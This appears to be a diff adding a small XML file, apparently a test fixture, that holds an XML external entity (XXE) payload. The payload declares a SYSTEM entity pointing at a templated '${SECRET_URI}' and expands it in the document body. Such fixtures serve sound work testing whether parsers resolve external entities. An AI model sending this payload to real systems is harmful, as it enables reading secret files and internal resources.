@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE r [<!ENTITY xxe SYSTEM "${SECRET_URI}">]>
+<r>&xxe;</r>
